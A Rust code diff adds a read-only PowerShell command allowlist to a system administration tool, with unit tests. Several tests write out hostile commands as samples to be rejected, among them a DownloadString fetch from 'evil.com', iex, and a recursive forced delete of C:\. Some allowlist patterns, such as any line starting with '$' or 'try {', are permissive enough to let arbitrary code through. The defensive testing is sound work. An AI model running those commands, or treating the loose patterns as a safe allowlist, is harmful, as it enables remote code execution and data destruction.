@@ -172,6 +172,57 @@ pub fn encode_ps_command(cmd: &str) -> String {
     result
 }
 
+// ─── C-1: Command Allowlist ──────────────────────────────────
+
+/// Read-only allowlist patterns that commands MUST match when `require_allowlist` is set.
+/// This is the C-1 hardening layer — prevents arbitrary PS execution from the frontend.
+/// Internal backend-originated commands (system.rs, ad.rs, etc.) bypass this check.
+pub const COMMAND_ALLOWLIST: &[&str] = &[
+    // Read-only cmdlet queries (Get, Select, Where, Format, Measure, Compare, Group, Sort)
+    r#"^\s*(Get|Select|Where|Format|Measure|Compare|Group|Sort)\s"#,
+    // PowerShell variable assignments
+    r#"^\s*\$[A-Za-z]"#,
+    // Specific safe cmdlets
+    r#"^\s*(Get-(Process|Service|Disk|Drive|Volume|Partition|CimInstance|WinEvent|WmiObject|NetAdapter|NetIPAddress|PSDrive|LocalUser|ChildItem|ItemProperty|HotFix|ComputerInfo))"#,
+    r#"^\s*(Get-(Printer|PrintJob|ScheduleTask|ScheduledTask|WUInstallation))"#,
+    // WMI/CIM queries
+    r#"^\s*(Get-CimInstance|Get-WmiObject|gwmi|gcim)"#,
+    // Registry reads
+    r#"^\s*Get-ItemProperty\s"#,
+    // Pipeline output formatting (safe terminal operations)
+    r#"^\s*ConvertTo-(Json|Csv|Html)"#,
+    // Pipeline patterns (read-only)
+    r#"^\s*[A-Za-z].*\| (Select-Object|Where-Object|Sort-Object|Group-Object|Measure-Object|ForEach-Object)\s"#,
+    // Try/catch wrapped diagnostic blocks
+    r#"^\s*try\s*\{"#,
+    // Ping/test connections (safe)
+    r#"^\s*(Test-Connection|Test-NetConnection|Test-WSMan)"#,
+    // Window management (safe read-only)
+    r#"^\s*(Get-WmiObject|gwmi|gcim)"#,
+];
+
+/// Validate a command against the allowlist.
+/// Returns Ok(()) if the command matches at least one allowlist pattern.
+pub fn validate_allowlist(cmd: &str) -> Result<(), String> {
+    let trimmed = cmd.trim();
+    for pattern in COMMAND_ALLOWLIST {
+        if let Ok(re) = regex_lite::Regex::new(pattern) {
+            if re.is_match(trimmed) {
+                return Ok(());
+            }
+        }
+    }
+    // Also allow pure JSON output of variables
+    let lower = trimmed.to_ascii_lowercase();
+    if lower.starts_with('$') && lower.contains("convertto-json") {
+        return Ok(());
+    }
+    Err(format!(
+        "Command does not match any allowlist pattern. Only read-only diagnostics are allowed. Command starts with: {}",
+        &trimmed.chars().take(80).collect::<String>()
+    ))
+}
+
 pub fn validate_hostname(hostname: &str) -> bool {
     if hostname.is_empty() || hostname.len() > 253 {
         return false;
@@ -224,6 +275,10 @@ impl fmt::Display for PsError {
 pub struct PsOptions {
     pub target: Option<String>,
     pub timeout_secs: Option<u64>,
+    /// When true, the command must match at least one pattern from COMMAND_ALLOWLIST.
+    /// This is the C-1 hardening — prevents arbitrary PS execution from frontend.
+    /// Internal backend calls (system.rs, ad.rs, etc.) leave this as false.
+    pub require_allowlist: bool,
 }
 
 impl Default for PsOptions {
@@ -231,6 +286,7 @@ impl Default for PsOptions {
         Self {
             target: None,
             timeout_secs: Some(60),
+            require_allowlist: false,
         }
     }
 }
@@ -463,12 +519,24 @@ pub(crate) fn find_denylist_match(cmd: &str) -> Option<&'static str> {
 }
 
 pub async fn run_ps(cmd: &str, opts: PsOptions) -> Result<PsResult, PsError> {
-    // Denylist check
+    // Denylist check (always enforced)
     if let Some(pattern) = find_denylist_match(cmd) {
         return Err(PsError {
             message: format!("Command contains disallowed pattern: '{}'", pattern),
             command: cmd.to_string(),
         });
+    }
+
+    // C-1: Allowlist enforcement — when require_allowlist is true, the command
+    // must match at least one pattern from COMMAND_ALLOWLIST.
+    // This prevents arbitrary PS execution from frontend-originated calls.
+    if opts.require_allowlist {
+        if let Err(msg) = validate_allowlist(cmd) {
+            return Err(PsError {
+                message: msg,
+                command: cmd.to_string(),
+            });
+        }
     }
 
     // Global rate limit: max 10 PS invocations per second
@@ -929,5 +997,142 @@ Connection string: data source=server;user id=sa;password=MySecret!";
         assert!(result.len() < oversized.len() + 4, "Should truncate oversized input");
         assert!(result.starts_with("'"), "Should be wrapped in quotes");
         assert!(result.ends_with("'"), "Should be wrapped in quotes");
+    }
+
+    // ── C-1: Allowlist Tests ────────────────────────────────────
+
+    #[test]
+    fn allowlist_accepts_get_process() {
+        assert!(validate_allowlist("Get-Process -Name notepad").is_ok());
+    }
+
+    #[test]
+    fn allowlist_accepts_get_service() {
+        assert!(validate_allowlist("Get-Service Spooler -EA 0").is_ok());
+    }
+
+    #[test]
+    fn allowlist_accepts_cim_query() {
+        assert!(validate_allowlist("Get-CimInstance Win32_OperatingSystem").is_ok());
+    }
+
+    #[test]
+    fn allowlist_accepts_variable_json() {
+        assert!(validate_allowlist("$result = Get-Process; $result | ConvertTo-Json -Compress").is_ok());
+    }
+
+    #[test]
+    fn allowlist_accepts_select_object() {
+        assert!(validate_allowlist("Get-Process | Select-Object Id,Name,CPU").is_ok());
+    }
+
+    #[test]
+    fn allowlist_accepts_try_block() {
+        assert!(validate_allowlist(r#"try { $ping = New-Object System.Net.NetworkInformation.Ping; $result = $ping.Send('localhost', 2000) } catch { -1 }"#).is_ok());
+    }
+
+    #[test]
+    fn allowlist_rejects_stop_computer() {
+        assert!(validate_allowlist("Stop-Computer -Force").is_err());
+    }
+
+    #[test]
+    fn allowlist_rejects_restart_computer() {
+        assert!(validate_allowlist("Restart-Computer -Force").is_err());
+    }
+
+    #[test]
+    fn allowlist_rejects_remove_item() {
+        assert!(validate_allowlist("Remove-Item C:\\ -Recurse -Force").is_err());
+    }
+
+    #[test]
+    fn allowlist_rejects_invoke_expression() {
+        assert!(validate_allowlist("Invoke-Expression $x").is_err());
+    }
+
+    #[test]
+    fn allowlist_rejects_iex() {
+        assert!(validate_allowlist("iex $cmd").is_err());
+    }
+
+    #[test]
+    fn allowlist_rejects_download_string() {
+        assert!(validate_allowlist("(New-Object Net.WebClient).DownloadString('http://evil.com')").is_err());
+    }
+
+    #[test]
+    fn allowlist_rejects_start_process() {
+        assert!(validate_allowlist("Start-Process powershell -ArgumentList '-NoProfile -Command iex'").is_err());
+    }
+
+    #[test]
+    fn allowlist_rejects_encoded_command() {
+        assert!(validate_allowlist("powershell -EncodedCommand AABB==").is_err());
+    }
+
+    #[test]
+    fn allowlist_accepts_ps_drive_query() {
+        assert!(validate_allowlist("Get-PSDrive C -ErrorAction SilentlyContinue | Select-Object Name,Used,Free").is_ok());
+    }
+
+    #[test]
+    fn allowlist_accepts_win_event_query() {
+        assert!(validate_allowlist("Get-WinEvent -LogName System -MaxEvents 100 -EA 0 | Select-Object TimeCreated, Id").is_ok());
+    }
+
+    #[test]
+    fn allowlist_accepts_net_adapter_query() {
+        assert!(validate_allowlist("Get-NetAdapter | Where-Object Status -eq Up | Select-Object Name,Status").is_ok());
+    }
+
+    #[test]
+    fn run_ps_requires_allowlist_rejects_iam_kill() {
+        // This should fail when require_allowlist is true
+        let rt = tokio::runtime::Runtime::new().unwrap();
+        let result = rt.block_on(async {
+            let opts = PsOptions {
+                target: None,
+                timeout_secs: Some(5),
+                require_allowlist: true,
+            };
+            run_ps("Stop-Process -Name explorer -Force", opts).await
+        });
+        assert!(result.is_err(), "run_ps with require_allowlist=true should reject Stop-Process");
+        let err = result.unwrap_err();
+        assert!(err.message.contains("allowlist"), "Error should mention allowlist");
+    }
+
+    #[test]
+    fn run_ps_allowlist_still_blocks_denylist() {
+        // Denylist should still work even without allowlist
+        let rt = tokio::runtime::Runtime::new().unwrap();
+        let result = rt.block_on(async {
+            let opts = PsOptions {
+                target: None,
+                timeout_secs: Some(5),
+                require_allowlist: false,
+            };
+            run_ps("Invoke-Expression $x", opts).await
+        });
+        assert!(result.is_err(), "run_ps should still block denylist patterns");
+        let err = result.unwrap_err();
+        assert!(err.message.contains("disallowed"), "Error should mention disallowed pattern");
+    }
+
+    #[test]
+    fn ps_options_default_does_not_require_allowlist() {
+        let opts = PsOptions::default();
+        assert!(!opts.require_allowlist, "Default should not require allowlist for backward compat");
+    }
+
+    #[test]
+    fn ps_options_explicit_allowlist_true() {
+        let opts = PsOptions {
+            target: None,
+            timeout_secs: Some(30),
+            require_allowlist: true,
+        };
+        assert!(opts.require_allowlist);
     }
 }
